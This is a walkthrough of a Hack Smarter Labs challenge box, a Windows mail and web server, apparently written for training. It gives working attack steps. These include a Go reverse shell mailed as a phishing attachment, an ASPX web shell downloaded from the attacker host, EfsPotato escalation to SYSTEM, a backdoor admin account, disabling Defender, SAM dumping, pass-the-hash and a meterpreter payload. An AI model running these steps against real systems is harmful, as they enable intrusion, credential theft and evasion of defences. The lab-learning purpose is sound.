@@ -1,0 +1,266 @@
+#+TITLE: Hack Smarter Labs — Evasive (Challenge Lab, Medium)
+#+AUTHOR:
+#+DATE: 2026-12-17
+#+OPTIONS: toc:2 num:t
+
+* Scenario and scope
+Small red team operation against a Windows box acting as both Mail and Web
+server (=winserver01.hs=). Goal: gain SYSTEM access and extract any sensitive
+information a threat actor could abuse.
+
+Rules of engagement worth keeping in mind:
+- The mail component has an anti-bruteforce mechanism: do *not* get locked
+  out, or an alert trips and the operation is over.
+- Windows Defender is on and up to date → no "famous" payloads.
+
+Attacker setup: Kali, tun0 IP =10.200.142.231=.
+
+* Recon
+Full TCP port scan with nmap against the target.
+#+begin_src sh
+nmap -sC -sV -vv --min-rate 1000 -T4 -oN nmap 10.1.203.57
+#+end_src
+
+Host =winserver01.hs= (WINSERVER01), Windows Server 2022. Exposed services:
+- 25/587 SMTP, 110 POP3, 143 IMAP → =hMailServer= (the mail server)
+- 80 → Microsoft IIS 10.0 (default page)
+- 135/139/445 → SMB / RPC
+- 3389 → RDP
+- 5985 → WinRM
+
+The web page on 80 is just the IIS default, so we start from SMB.
+
+* Guest access and user enumeration
+The server accepts SMB authentication as =guest= with an empty password.
+#+begin_src sh
+nxc smb winserver01.hs -u guest -p ''
+nxc smb winserver01.hs -u guest -p '' --shares
+#+end_src
+The =docs= share is readable as guest. Since =IPC$= is reachable too, we
+enumerate users with an RID brute force.
+#+begin_src sh
+nxc smb winserver01.hs -u guest -p '' --rid-brute
+#+end_src
+Two users show up: =roger= and =alfonso=.
+
+Spidering the shares to list the files present:
+#+begin_src sh
+nxc smb winserver01.hs -u guest -p '' -M spider_plus
+smbclient //winserver01.hs/docs -U 'guest%'
+#  get mail_doc.pdf
+#  get old_user_setup_doc.pdf
+#+end_src
+
+The =docs= share holds two PDFs:
+- =mail_doc.pdf=: a message from =alfonso= to =roger= asking for an
+  executable to be sent over by mail.
+- =old_user_setup_doc.pdf=: an onboarding document leaking the default
+  password =password=. Being an old setup, the real password is likely a
+  slight variation of it.
+
+* Foothold: roger's credentials
+Trying the default password and a small variation of it against the users we
+found, =roger= is still aligned with the "new" default:
+#+begin_src sh
+nxc smb winserver01.hs -u roger -p 'NewUser2024!' --shares
+#+end_src
+The credentials =roger:NewUser2024!= are valid. We deliberately test a single
+candidate at a time to avoid tripping the mail anti-bruteforce lockout.
+
+* Shell as alfonso (phishing over the mail server)
+The PDF asks for an executable and we have a mail server in front of us, so
+the intended path is to mail =alfonso= an executable that he will run, giving
+us a reverse shell.
+
+We confirm alfonso's address from the PDF metadata (=alfonso@winserver01.hs=):
+#+begin_src sh
+exiftool mail_doc.pdf
+#+end_src
+And verify roger can authenticate to the mail server with the recovered
+password:
+#+begin_src sh
+curl --url "pop3://winserver01.hs/" --user 'roger@winserver01.hs:NewUser2024!' -v
+#+end_src
+
+** Reverse shell (Defender bypass)
+Defender is on, so instead of a known payload we use a tiny Go reverse shell
+compiled for Windows. Simple, not stealthy, but undetected in this setup.
+
+=reverse.go=:
+#+begin_src go
+package main
+
+import (
+    "net"
+    "os/exec"
+)
+
+func main() {
+    c, _ := net.Dial("tcp", "10.200.142.231:4445")
+    cmd := exec.Command("powershell")
+    cmd.Stdin = c
+    cmd.Stdout = c
+    cmd.Stderr = c
+    cmd.Run()
+}
+#+end_src
+
+Compiled on a Windows host:
+#+begin_src sh
+go build -o reverse.exe reverse.go
+#+end_src
+
+** Delivery
+Start a handler (Penelope auto-upgrades the shell and manages sessions):
+#+begin_src sh
+penelope -p 4445
+#+end_src
+Then send the executable as =roger= to =alfonso= with swaks, authenticating
+with the recovered credentials:
+#+begin_src sh
+swaks \
+  --to 'alfonso@winserver01.hs' \
+  --from 'roger@winserver01.hs' \
+  --header 'Subject: mail_doc - executable' \
+  --body 'Here is the executable you asked for:' \
+  --attach-type application/octet-stream \
+  --server winserver01.hs --port 25 --timeout 20s \
+  --auth LOGIN \
+  --auth-user 'roger@winserver01.hs' --auth-password 'NewUser2024!' \
+  --attach @reverse.exe
+#+end_src
+After about a minute the attachment is executed and we land a shell as
+=alfonso=. A scheduled =mail.ps1= loop on the box periodically runs the
+delivered binary from =C:\Windows\Tasks\mail\=, which is what fires our
+payload.
+
+** Loot on alfonso
+On the Desktop / Documents of =alfonso= we find:
+- =merger_info.pdf= → contains the data for the *first objective*.
+- =Database.kdbx= → a KeePass database (well protected, left for later).
+- =mail.ps1= → the scheduler script mentioned above.
+
+Penelope's upload/download is blocked on this host, so we stage the files
+through the readable =docs= SMB share and pull them down:
+#+begin_src sh
+# on target
+copy Desktop\merger_info.pdf C:\Docs
+copy Documents\Database.kdbx C:\Docs
+copy Documents\mail.ps1 C:\Docs
+# on attacker
+smbclient //winserver01.hs/docs -U 'guest%'   # get merger_info.pdf / Database.kdbx / mail.ps1
+#+end_src
+=merger_info.pdf= gives us the first objective. The KeePass DB resists
+offline cracking, so we come back to it at the end.
+
+* Shell as iis apppool\defaultapppool
+During recon we noted the IIS web server on port 80. The =wwwroot= folder is
+writable: the ACL on =C:\inetpub\wwwroot= grants =BUILTIN\Users= Modify /
+Synchronize, so we can drop a web shell.
+
+We use an ASPX reverse shell (InsomniaShell), with host/port set to our
+machine. Penelope's upload is blocked, so we serve the file over HTTP and pull
+it onto the target:
+#+begin_src sh
+# attacker
+python3 -m http.server 80
+#+end_src
+#+begin_src powershell
+# target
+powershell.exe -NoProfile -ExecutionPolicy Bypass -Command "(New-Object System.Net.WebClient).DownloadFile('http://10.200.142.231/shell.aspx','C:\inetpub\wwwroot\shell.aspx')"
+#+end_src
+Start a second handler (=penelope -p 4446=) and browse to the shell:
+#+begin_src sh
+curl http://winserver01.hs/shell.aspx
+#+end_src
+We get a session as =iis apppool\defaultapppool=, which holds
+=SeImpersonatePrivilege=.
+
+* Privilege escalation to SYSTEM
+With =SeImpersonatePrivilege= we use a potato exploit — EfsPotato, which can
+be compiled on the box and goes undetected. A .NET v4 compiler is present:
+#+begin_src powershell
+dir C:\Windows\Microsoft.Net\Framework\v4.0.30319\csc.exe
+#+end_src
+Download and compile the exploit, then confirm SYSTEM:
+#+begin_src powershell
+powershell.exe -NoProfile -ExecutionPolicy Bypass -Command "(New-Object System.Net.WebClient).DownloadFile('http://10.200.142.231/EfsPotato.cs','./EfsPotato.cs')"
+C:\Windows\Microsoft.Net\Framework\v4.0.30319\csc.exe EfsPotato.cs -nowarn:1691,618
+.\EfsPotato.exe whoami          # nt authority\system
+#+end_src
+
+** Persisting as a local admin
+Through the exploit we add a new local account and put it in the
+administrators group (neutral operator account):
+#+begin_src powershell
+.\EfsPotato.exe "cmd.exe /c net user pentest Password123! /add && net localgroup administrators pentest /add"
+#+end_src
+WinRM and remote SAM access fail at first: the box has no
+=LocalAccountTokenFilterPolicy= value, so local admins get a filtered token
+over the network. We add the registry value (again via the potato, as SYSTEM):
+#+begin_src powershell
+.\EfsPotato.exe 'cmd.exe /c reg add "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System" /v LocalAccountTokenFilterPolicy /t REG_DWORD /d 1 /f'
+#+end_src
+Now the account works over WinRM and can dump the SAM (*second objective*):
+#+begin_src sh
+evil-winrm -i winserver01.hs -u pentest -p 'Password123!'
+nxc smb winserver01.hs -u pentest -p 'Password123!' --sam
+#+end_src
+
+* Final objective: the KeePass credit card
+The last objective is a credit card number stored in =Database.kdbx=, which we
+couldn't crack. The trick: =alfonso= keeps a KeePass session open on the
+desktop, so instead of cracking it we read it off his screen.
+
+First, disable Defender with the local admin account:
+#+begin_src powershell
+Set-MpPreference -DisableRealtimeMonitoring $true
+#+end_src
+Get back in as =alfonso= (pass-the-hash with the SAM dump, adding him to
+Remote Management Users for convenience):
+#+begin_src sh
+net localgroup "Remote Management Users" alfonso /add
+evil-winrm -i winserver01.hs -u alfonso -H <alfonso_NT_hash>
+#+end_src
+Confirm a KeePass process is running in that session:
+#+begin_src powershell
+Get-Process
+#+end_src
+
+To capture the unlocked database we need to see the desktop, so we grab a
+screenshot via a C2 that supports it (Metasploit/meterpreter). Build and run a
+meterpreter payload, upload it with Evil-WinRM, and catch it on a handler:
+#+begin_src sh
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.200.142.231 LPORT=443 -f exe > shell.exe
+# msf6 > use multi/handler ; set payload windows/x64/meterpreter/reverse_tcp
+#        set LHOST tun0 ; set LPORT 443 ; run
+#+end_src
+#+begin_src
+meterpreter > screenshot
+#+end_src
+The first screenshot shows the KeePass window, but our shell/script windows
+pop over it. We kill the overlapping windows and re-shoot:
+#+begin_src powershell
+Stop-Process -Name "reverse" -Force
+Stop-Process -Name "Powershell" -Force
+#+end_src
+#+begin_src
+meterpreter > screenshot
+#+end_src
+The clean screenshot exposes the credit card number — the *final objective*.
+
+Note: on recent Metasploit builds (≈6.4.94) the screenshot feature is broken.
+If it misbehaves, an alternative is to reset =alfonso='s password and RDP into
+the live session to read the KeePass entry directly.
+
+* Takeaways
+- Guest-readable SMB share + RID brute leaked both users and the onboarding
+  default password.
+- The mail server itself was the delivery channel: an attacker-controlled
+  account (=roger=) phished =alfonso= with a custom Go binary to dodge Defender.
+- Writable =wwwroot= gave a second foothold as the IIS app pool identity, which
+  carried =SeImpersonate= → EfsPotato → SYSTEM.
+- =LocalAccountTokenFilterPolicy= had to be set before a local admin could act
+  over the network (WinRM / remote SAM).
+- Final secret lived in an uncrackable KeePass DB but was readable straight off
+  an open session via a screenshot.
